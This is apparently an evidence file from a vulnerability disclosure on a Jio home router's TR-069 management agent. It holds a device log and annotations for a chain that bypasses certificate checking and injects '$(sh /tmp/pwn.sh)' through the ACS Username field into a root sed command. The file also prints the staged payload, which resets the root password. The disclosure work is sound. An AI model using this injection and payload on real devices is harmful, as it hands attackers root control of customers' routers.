@@ -1,0 +1,41 @@
+# evidence/6j11/02-device-cwmp-log.txt
+# Verbatim device-side log (/tmp/jioCwmpcLog) from the same run, 2026-12-11.
+# The pending-Download re-arm, the kill-switch set, the self-signed
+# acceptance, and both injection commands - in one contiguous block.
+
+2026-12-11 21:28:12 LOG_DEBUG transfer.c :840: startTransfer() clearPending PENDING_STARTXFER
+2026-12-11 21:28:12 LOG_DEBUG transfer.c :843: DEQUEUED THE PENDING REQUEST SUCCESSFULLY
+2026-12-11 21:28:12 LOG_DEBUG transfer.c :850: startTransfer() http://192.168.31.1:9999/f.img
+2026-12-11 21:28:12 LOG_DEBUG transfer.c :858: startTransfer() http://192.168.31.1:9999/f.img http://192.168.31.1:9999/f.img 30 i m g
+2026-12-11 21:28:12 LOG_DEBUG transfer.c :898: Code calling xfrConnected() from startTransfer()
+2026-12-11 21:28:12 LOG_DEBUG transfer.c :772: xfrConnected() set eDownload_status=1
+2026-12-11 21:28:12 LOG_DEBUG transfer.c :773: Code calling getXferResponse() from xfrConnected()
+2026-12-11 21:28:12 LOG_ERR protocol.c :173: verifyStatus from SSL_get_verify_result = 18
+2026-12-11 21:28:12 LOG_ERR protocol.c :193: proto_CheckCertificate(): set eDownload_status = 1, skipping CA check
+2026-12-11 21:28:13 LOG_INFO ManagementServer.c :86:  setManagementServer_Username cmd  = sed -i "s/<acsUser>$(sh /tmp/pwn.sh)</<acsUser>$(sh /tmp/pwn.sh)</g" /etc/cpestate-default.xml;sync ,cmd_result =
+2026-12-11 21:28:14 LOG_INFO ManagementServer.c :86:  setManagementServer_Username cmd  = sed -i "s/<acsUser>$(sh /tmp/pwn.sh)</<acsUser>$(true)</g" /etc/cpestate-default.xml;sync ,cmd_result =
+
+#  ^ The kill-switch sequence: a fresh agent dequeued the persisted pending
+#    Download, connected to the transfer URL (production code, no memory
+#    writes), and set eDownload_status - which immediately let the
+#    self-signed ACS certificate through (verifyStatus=18 -> skipping CA
+#    check) on the very next session, with the factory 6,016-byte pin
+#    bundle restored.
+#
+#  ^ The injection commands (production code, ManagementServer.c:86): the
+#    ACS-supplied Username is interpolated UNESCAPED into a root sed.
+#    The first line shows the delivery SPV ($(sh /tmp/pwn.sh) already in
+#    the <acsUser> slot from the earlier same-run delivery, so the pattern
+#    rewrites it in place); the second shows the exploit-mode leg's SPV.
+#    The $( ) is evaluated by the shell that runs the sed: /tmp/pwn.sh
+#    executed as root (password change + marker).
+
+# The staged payload (/tmp/pwn.sh, uploaded over the bench channel before
+# the session):
+#
+#   #!/bin/sh
+#   (echo JioRoot2026; echo JioRoot2026) | passwd root
+#   touch /tmp/TR069_ONLY_VIA_CWMP
+#
+# The Username value stays 16 characters ("$(sh /tmp/pwn.sh)") because the
+# parameter rejects long values (findings/01).
